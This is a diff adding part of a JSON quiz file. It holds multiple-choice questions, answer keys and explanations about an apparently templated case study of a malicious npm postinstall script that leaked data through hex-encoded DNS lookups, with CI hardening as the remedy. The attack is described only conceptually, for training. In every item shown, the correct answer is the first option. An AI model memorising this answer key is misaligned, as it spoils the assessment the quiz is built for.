+        "options": [
+          "Coupled boundary interactions behind Transitive Postinstall Supply-Chain Injection accumulated silently until a nonlinear threshold was breached.",
+          "Operators disabled all logging systems during the baseline window.",
+          "No physical or logical relationship connects upstream conditions to Outbound Egress Queries.",
+          "External Perimeter DDoS or Credential Stuffing temporarily suppressed all downstream metrics until mitigation began."
+        ],
+        "correct_index": 0,
+        "explanation": "Local component health can hide systemic coupling risk until the threshold driving Transitive Postinstall Supply-Chain Injection is crossed."
+      },
+      {
+        "question": "In Record 05, why is comparing matched pre-fix and post-fix intervals critical?",
+        "options": [
+          "It verifies that peak Outbound Egress Queries genuinely fell from 740 to 98 req/min under comparable stress conditions.",
+          "It proves that monitoring can safely be turned off permanently afterward.",
+          "It shows that External Perimeter DDoS or Credential Stuffing only occurs during unmatched intervals.",
+          "It replaces the need to understand the mechanism in Record 02."
+        ],
+        "correct_index": 0,
+        "explanation": "Controlling for comparable load ensures the observed improvement comes from the structural fix rather than lighter demand."
+      },
+      {
+        "question": "Which diagnostic habit from the peer forum best prevents tunnel vision in future cybersecurity cases?",
+        "options": [
+          "Pairing every initial suspect with an explicit falsification test and pivoting promptly when predicted signatures are absent.",
+          "Committing fully to the first plausible narrative until all mitigation budgets are spent.",
+          "Ignoring chronological order whenever summary charts already show a large spike.",
+          "Treating negative findings as measurement errors rather than discriminating clues."
+        ],
+        "correct_index": 0,
+        "explanation": "Explicit falsification criteria stop teams from clinging to plausible-sounding traps like External Perimeter DDoS or Credential Stuffing."
+      },
+      {
+        "question": "How does Record 03's chronology strengthen the mechanistic proof in Record 02?",
+        "options": [
+          "It confirms the triggering condition for Transitive Postinstall Supply-Chain Injection preceded the surge in Outbound Egress Queries rather than following it.",
+          "It shows the surge occurred before any upstream trigger existed.",
+          "It replaces quantitative measurements with purely qualitative anecdotes.",
+          "It proves that escalation happened instantaneously with zero precursor phase."
+        ],
+        "correct_index": 0,
+        "explanation": "Establishing temporal precedence verifies that the proposed mechanism acted as the cause rather than a consequence."
+      },
+      {
+        "question": "Why did hex-encoded DNS lookups bypass the organization’s strict outbound HTTP proxy?",
+        "options": [
+          "DNS queries travel over UDP/53 to internal resolvers rather than traversing application-layer HTTP proxies.",
+          "HTTP proxies automatically decrypt and strip Node.js postinstall hooks.",
+          "Hex encoding converts DNS traffic into encrypted SSH packets.",
+          "Internal build runners had no access to environment variables."
+        ],
+        "correct_index": 0,
+        "explanation": "Covert DNS tunneling piggybacks on allowed name resolution, bypassing web-only egress controls."
+      },
+      {
+        "question": "Which CI hardening control directly neutralizes malicious package lifecycle scripts during installation?",
+        "options": [
+          "Enforcing frozen lockfiles with SHA-512 integrity checks and running installs with lifecycle scripts disabled.",
+          "Allowing caret version ranges so security patches install silently on every build.",
+          "Replacing outbound firewalls with faster public DNS resolvers.",
+          "Storing signing keys directly inside package.json metadata."
+        ],
+        "correct_index": 0,
+        "explanation": "Frozen lockfiles (npm ci) plus --ignore-scripts and least-privilege secret scoping stop silent postinstall execution."
+      }
+    ]
+  }
+}
